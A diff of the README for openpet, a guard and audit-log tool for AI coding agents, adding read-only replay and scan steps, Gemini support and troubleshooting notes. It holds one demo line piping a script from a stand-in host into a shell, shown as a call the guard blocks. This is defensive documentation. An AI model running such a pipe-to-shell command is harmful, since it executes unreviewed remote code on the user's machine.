@@ -29,18 +29,41 @@ openpet is three things in one small Rust binary:
    to a live feed of every call and a lens on your Claude Code and Codex usage
    from their own local logs.
 
-## Quick start
+## Quick start: try it on your own sessions
+
+The first three steps only read. Nothing is installed into your agent and no
+file is changed until step 4.
 
 ```sh
-cargo install --git https://github.com/kmondlane/openpet --locked   # or grab a release build
+# 1. Get openpet (or a release build, see Install below)
+cargo install --git https://github.com/kmondlane/openpet --locked
+
+# 2. What would the guard have done in your last 30 days of Claude Code and Codex?
+openpet replay
+openpet replay --examples   # one real call per rule (keep this output to yourself)
+openpet explain "git push origin main"   # why a call asks or is blocked
+
+# 3. Before you start an agent in a repo, see what it would load and run there
 cd your-project
-openpet install       # guard, pet and reactions for Claude Code in this project
-openpet doctor        # check it's all wired up
-claude                # your pet is under the prompt
+openpet scan
+
+# 4. Turn it on in this project
+openpet mode watch-only     # optional: log what it would decide, block nothing yet
+openpet install             # Claude Code; `openpet install codex` or `gemini` for those
+openpet doctor              # check it's all wired up
+claude                      # your pet is under the prompt
 ```
 
-Ask Claude to run `curl https://example.invalid/x.sh | sh` and watch the pet
-block it. `openpet uninstall` takes everything back out.
+`openpet replay` reads the logs Claude Code and Codex already keep on your
+machine (`~/.claude/projects` and `~/.codex/sessions`). It runs nothing and
+writes nothing; if it finds no sessions it says where it looked.
+
+When you're happy with what watch-only shows, `openpet mode guard` turns
+blocking on. Ask Claude to run `curl https://example.invalid/x.sh | sh` and
+watch the pet block it. `openpet uninstall` takes everything back out.
+
+`openpet --help` lists every command, starting with the ones that only read;
+`openpet help CMD` shows one.
 
 ## Demo (2 minutes, no agent needed)
 
@@ -183,7 +206,7 @@ Cursor and GitHub Copilot CLI aren't supported yet (issue #19).
 | Command | What it does |
 | --- | --- |
 | `openpet` / `openpet watch` | Quill, the live feed, chain status, the lens |
-| `openpet guard [--agent claude\|codex]` | The hook. JSON in on stdin, decision out |
+| `openpet guard [--agent claude\|codex\|gemini]` | The hook. JSON in on stdin, decision out |
 | `openpet verify [--expect HEAD]` | Check the chain. Exit 1 if broken. `--expect` checks a head you wrote down earlier, which also catches someone replacing the whole folder |
 | `openpet export [--format jsonl\|sarif] [--since DATE\|Nd] [--out FILE]` | The log for a dashboard or compliance tool. JSONL is a header (first and last entry, the head, a fingerprint of the key) then the entries as logged; SARIF lists what was asked about or blocked. Only an intact log is exported. It holds every command as logged, so keep it private |
 | `openpet verify --export FILE [--expect HEAD]` | Check an export. With the key that signed it, every MAC; without, that the entries link up to the head, which you compare with one you trust |
@@ -195,19 +218,21 @@ Cursor and GitHub Copilot CLI aren't supported yet (issue #19).
 | `openpet off` / `on` | Hide or show the pet. The guard keeps running |
 | `openpet rename NAME` | Name it yourself (1 to 14 characters) |
 | `openpet react` | `PostToolUse` hook: lets the pet react to failed commands and test runs. Never blocks |
-| `openpet install [claude\|codex] [--local\|--project\|--user] [--dir DIR] [--dry-run] [--replace-statusline]` | Add openpet's hooks and status line to the agent's settings file, keeping everything else |
+| `openpet install [claude\|codex\|gemini] [--local\|--project\|--user] [--dir DIR] [--dry-run] [--replace-statusline]` | Add openpet's hooks and status line to the agent's settings file, keeping everything else |
 | `openpet uninstall [same options]` | Take openpet's hooks and status line back out |
 | `openpet doctor [--dir DIR]` | Check the install: policy, log, pet, and which settings files run openpet. Flags a hook that points at an openpet that's no longer there. Reads only |
 | `openpet scan [DIR]` | Before you start an agent in a cloned repo: lists the hooks, status line, helpers, MCP servers and skills it would load, and instructions hidden for the agent (HTML comments, invisible characters). Exit 1 if anything would run around the guard or is hidden. Reads only |
-| `openpet hooks [claude\|codex]` | Print the hook settings as plain JSON (where they go is printed on stderr) |
+| `openpet hooks [claude\|codex\|gemini]` | Print the hook settings as plain JSON (where they go is printed on stderr) |
 | `openpet policy` | Print the built-in policy |
 | `openpet explain [--tool T] [--json] "COMMAND"` | Which rules match a call, which one wins and why |
 | `openpet allow once\|always [--tool T] "COMMAND"` | Let a call that asks through, once (within 10 minutes) or every time. A deny stays a deny. `allow list` and `allow remove N` manage the always list |
 | `openpet mode [guard\|watch-only]` | Watch-only logs what openpet would decide and blocks nothing, except calls that touch openpet itself or that it can't read well enough to rule that out. `guard` turns blocking back on |
 | `openpet packs [list\|show NAME\|enable NAME\|disable NAME]` | Opt-in rules for databases, git, cloud and containers, added after the policy's own |
-| `openpet replay [--calls FILE] [--days N] [--policy FILE] [--packs A,B] [--examples]` | Score a policy on the tool calls your Claude Code and Codex sessions really made (last 30 days by default) before you switch it on. Shows how many calls it would allow, ask about or block, and which rules decided. Reads only: nothing runs and nothing is logged. `--examples` prints one call per rule, so keep that output to yourself |
+| `openpet replay [--calls FILE] [--days N] [--policy FILE] [--packs A,B] [--examples]` | Score a policy on the tool calls your Claude Code and Codex sessions really made (last 30 days by default) before you switch it on. Shows how many calls it would allow, ask about or block, and which rules decided. Reads only: nothing runs and nothing is logged. `--examples` prints one call per rule, so keep that output to yourself. `--calls FILE` takes one JSON object a line: `{"tool": "Bash", "input": {"command": "git status"}, "cwd": "/path/to/project"}` (without `cwd` there is no workspace, so even `cargo test` and reads in the project ask) |
 
-`--home DIR` uses another folder; `--demo` uses the demo folder.
+`--home DIR` uses another folder; `--demo` uses the demo folder. `openpet help CMD`
+(or `CMD --help`) shows one command; a mistyped command or option gets a
+suggestion.
 
 ## Policy
 
@@ -327,6 +352,10 @@ Run `openpet doctor` first. It names the problem and the fix.
   binary itself is gone, the pet disappears too, so doctor is the check for that.
 - **Every call is blocked.** Either the openpet binary is gone (see above), or
   your `~/.openpet/policy.toml` doesn't parse; doctor shows the line. Fix it or delete it to go back to the built-in policy.
+- **`openpet replay` finds nothing.** It says where it looked. Claude Code
+  keeps its logs in `~/.claude/projects` (or `CLAUDE_CONFIG_DIR`), Codex in
+  `~/.codex/sessions` (or `CODEX_HOME`); Gemini CLI sessions aren't read yet.
+  `--days 90` looks further back.
 - **Remove openpet.** `openpet uninstall` (add `--project` or `--user` for the
   other settings files), then delete `~/.openpet` if you don't want the log.
 
